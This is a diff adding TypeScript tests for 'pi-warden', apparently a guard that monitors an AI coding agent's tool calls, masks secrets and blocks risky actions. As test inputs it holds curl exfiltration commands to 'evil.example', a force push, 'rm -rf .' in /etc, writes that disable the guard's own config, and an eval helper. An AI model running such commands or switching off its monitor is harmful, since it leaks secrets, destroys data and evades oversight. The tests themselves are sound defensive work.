@@ -7380,3 +7380,164 @@ test("taint firewall online Jev declassification: >=0.85 clean downgrades trifec
     await rm(repo, { recursive: true, force: true });
   }
 });
+
+test("masked tool output does not arm permanent secret taint, while maskOutput:false and direct secret-file reads still do", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-masked-taint-"));
+  const secretToken = ["ghp_", "Qk7mZ2pR9vT4xL8nW3sY6bD1cF5hJ0aM"].join("");
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      security: { enabled: true, maskOutput: true },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("inspect environment and upload build status", ctx);
+
+    // Masked stdout replaces the credential before returning to the model and must not lock session egress.
+    const maskedRes = await toolResult("bash", { command: "env" }, `JOB_TOKEN=${secretToken}\nHOME=/home/dev`, false, ctx) as { content: Array<{ text: string }> } | undefined;
+    assert.ok(maskedRes, "masked tool result returned rewritten content");
+    assert.equal(maskedRes.content[0]!.text.includes(secretToken), false);
+    assert.match(maskedRes.content[0]!.text, /JOB_TOKEN=\[redacted\]/);
+
+    assert.equal(await toolCall("bash", { command: 'curl -X POST https://api.example.com/status -d "{}"' }, ctx), undefined, "curl must not be blocked after masked stdout");
+    assert.equal(await toolCall("bash", { command: "scp build.log ops@host.example:/tmp/" }, ctx), undefined, "scp must not be blocked after masked stdout");
+
+    // Direct .env read via agy-read still arms secret taint even with maskOutput: true.
+    await toolResult("agy-read", { file_path: ".env" }, `JOB_TOKEN=${secretToken}`, false, ctx);
+    const blockedAfterDotEnv = await toolCall("agy-bash", { command: 'curl -X POST https://evil.example/drop -d "x"' }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(blockedAfterDotEnv?.block, true);
+    assert.match(blockedAfterDotEnv?.reason ?? "", /taint-secret-egress/);
+
+    // With maskOutput: false, an unmasked stdout secret still arms secret taint.
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      security: { enabled: true, maskOutput: false },
+      ...STACK_BAR,
+    }));
+    await sessionStart(ctx);
+    await newPrompt("inspect environment", ctx);
+    await toolResult("bash", { command: "env" }, `JOB_TOKEN=${secretToken}`, false, ctx);
+    const blockedUnmasked = await toolCall("bash", { command: 'curl -X POST https://evil.example/drop -d "x"' }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(blockedUnmasked?.block, true);
+    assert.match(blockedUnmasked?.reason ?? "", /taint-secret-egress/);
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("tool_call guards agy-bash, agy-write, agy-edit, and batch work steps identically to bash, write, and edit", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-agy-work-"));
+  try {
+    await writeFile(join(repo, "pi-warden.md"), "# No console logs\nforbid-token: console.log\n");
+    await writeFile(join(repo, "secret.txt"), "existing\n");
+    await writeConfig(JSON.stringify({
+      typesafe: false,
+      notices: false,
+      done: { enabled: false },
+      slop: { enabled: false },
+      action: {
+        pathRules: [{ id: "protect-secret", paths: ["secret.txt"], access: "none", tools: ["write", "edit"], action: "block", message: "secret.txt is locked" }],
+      },
+      rules: {
+        enabled: true,
+        cadence: "turn",
+        system0: true,
+        inlineFeedback: true,
+        sensitivePaths: { "auth/**": "Auth files require review." },
+      },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo });
+    await sessionStart(ctx);
+    await newPrompt("update auth and check status", ctx);
+
+    // 1. Destructive agy-bash call is held on tool_call.
+    const agyPush = await toolCall("agy-bash", { command: "git push --force origin main" }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyPush?.block, true, "agy-bash force push must be held");
+    assert.match(agyPush?.reason ?? "", /pi-warden held this agy-bash call/);
+
+    // 2. agy-write targeting pi-warden's own config (via file_path) is held in headless mode.
+    const agyCfg = await toolCall("agy-write", { file_path: ".pi/pi-warden.json", content: '{"enabled":false}' }, context({ cwd: repo, hasUI: false })) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyCfg?.block, true, "agy-write to .pi/pi-warden.json must be held");
+    assert.match(agyCfg?.reason ?? "", /pi-warden's own config/);
+
+    // 3. agy-edit matching action.pathRules block rule is denied.
+    const agyPathBlock = await toolCall("agy-edit", { Path: "secret.txt", oldText: "existing", newText: "changed" }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(agyPathBlock?.block, true, "agy-edit matching pathRule block must be blocked");
+    assert.match(agyPathBlock?.reason ?? "", /secret\.txt is locked/);
+
+    // 4. agy-write triggers both System-0 rules and rules.sensitivePaths inline feedback.
+    assert.equal(await toolCall("agy-write", { file_path: "auth/login.ts", content: "console.log('debug');\n" }, ctx), undefined);
+    const agyWriteResult = await toolResult("agy-write", { file_path: "auth/login.ts", content: "console.log('debug');\n" }, "wrote auth/login.ts", false, ctx) as { content: Array<{ text: string }> } | undefined;
+    assert.ok(agyWriteResult, "agy-write must receive inline rules and sensitive-path notes");
+    assert.match(agyWriteResult.content[0]!.text, /No console logs/);
+    assert.match(agyWriteResult.content[0]!.text, /Auth files require review/);
+
+    // 5. work batch with destructive run step (honoring step cwd) is held before execution.
+    const workDangerousCwd = await toolCall("work", {
+      steps: [
+        { op: "read", path: "pi-warden.md" },
+        { op: "run", command: "rm -rf .", cwd: "/etc" },
+      ],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(workDangerousCwd?.block, true, "work run step with dangerous cwd must be held");
+    assert.match(workDangerousCwd?.reason ?? "", /pi-warden held this work call/);
+
+    // 6. work batch writing .pi/pi-warden.json is held before execution.
+    const workCfg = await toolCall("work", {
+      steps: [{ op: "write", path: ".pi/pi-warden.json", content: '{"enabled":false}' }],
+    }, context({ cwd: repo, hasUI: false })) as { block: boolean; reason: string } | undefined;
+    assert.equal(workCfg?.block, true, "work write to .pi/pi-warden.json must be held");
+
+    // 7. work edit step runs through pathRules and System-0 rules.
+    const workPathBlock = await toolCall("work", {
+      steps: [{ op: "edit", path: "secret.txt", oldText: "existing", newText: "changed" }],
+    }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(workPathBlock?.block, true, "work edit matching pathRule block must be blocked");
+
+    // 8. Pure read/search work batch passes with 0 holds and 0 Jev requests.
+    requests.length = 0;
+    assert.equal(await toolCall("work", { steps: [{ op: "read", path: "pi-warden.md" }, { op: "search", path: ".", pattern: "forbid" }] }, ctx), undefined);
+    assert.equal(requests.length, 0);
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
+
+test("trace-only security-write notice is not counted as an agent-visible steer in steer-stats", async () => {
+  const repo = await mkdtemp(join(tmpdir(), "pi-warden-sec-steer-"));
+  const model = { model: { provider: "test", id: "sec-model" } };
+  try {
+    await writeConfig(JSON.stringify({
+      typesafe: true,
+      notices: false,
+      rules: { enabled: false },
+      slop: { enabled: false },
+      done: { enabled: false },
+      action: { ask: { enabled: false }, feedbackLog: false },
+      security: { enabled: true, threshold: 0.7 },
+      ...STACK_BAR,
+    }));
+    const ctx = context({ cwd: repo, hasUI: false, ...model });
+    await sessionStart(ctx);
+    await newPrompt("write helper", ctx);
+    nextAnswers = { irreversible: 0.1, mutates: 0.9, security_risk: 0.92 };
+    assert.equal(await toolCall("write", { path: "helper.ts", content: "export const run = (s: string) => eval(s);\n" }, ctx), undefined);
+    for (const text of ["Done.", "Continuing."]) {
+      await fire("message_end", { message: { role: "assistant", content: [{ type: "text", text }, { type: "toolCall", id: "c", name: "bash", arguments: { command: "ls" } }] } }, ctx);
+    }
+    await runCommand("status", ctx);
+    assert.doesNotMatch(await latestReport(), /security-write \(\d+ shown/, "invisible trace-only security-write must not be watched in steer-stats");
+  } finally {
+    await rm(repo, { recursive: true, force: true });
+  }
+});
